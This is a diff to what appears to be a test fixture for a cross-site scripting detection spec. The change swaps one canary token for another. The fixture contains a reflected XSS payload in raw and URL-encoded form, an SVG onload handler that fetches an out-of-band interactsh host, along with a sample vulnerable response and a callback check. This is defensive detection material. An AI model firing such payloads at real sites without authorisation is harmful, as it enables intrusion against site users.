@@ -15,17 +15,17 @@ description: Cross-Site Scripting の機械的判定基準
     "response": {"status": 200, "body": "<html>...Results for: hello...</html>", "content_type": "text/html"}
   },
   "canary_probe": {
-    "canary_token": "bbxss7f3a9",
-    "request": {"method": "GET", "url": "/search?q=bbxss7f3a9"},
-    "response": {"status": 200, "body": "...Results for: bbxss7f3a9...", "content_type": "text/html"}
+    "canary_token": "nzxss7f3a9",
+    "request": {"method": "GET", "url": "/search?q=nzxss7f3a9"},
+    "response": {"status": 200, "body": "...Results for: nzxss7f3a9...", "content_type": "text/html"}
   },
   "payload_probe": {
-    "payload": "<svg/onload=fetch('//oob.interactsh.com/bbxss7f3a9')>",
-    "request": {"method": "GET", "url": "/search?q=%3Csvg%2Fonload%3Dfetch%28%27%2F%2Foob.interactsh.com%2Fbbxss7f3a9%27%29%3E"},
-    "response": {"status": 200, "body": "...<svg/onload=fetch('//oob.interactsh.com/bbxss7f3a9')>..."}
+    "payload": "<svg/onload=fetch('//oob.interactsh.com/nzxss7f3a9')>",
+    "request": {"method": "GET", "url": "/search?q=%3Csvg%2Fonload%3Dfetch%28%27%2F%2Foob.interactsh.com%2Fnzxss7f3a9%27%29%3E"},
+    "response": {"status": 200, "body": "...<svg/onload=fetch('//oob.interactsh.com/nzxss7f3a9')>..."}
   },
   "oob_check": {
-    "interactsh_session": "bbxss7f3a9.interactsh.com",
+    "interactsh_session": "nzxss7f3a9.interactsh.com",
     "callbacks_received": 0,
     "observation_window_seconds": 60
   }
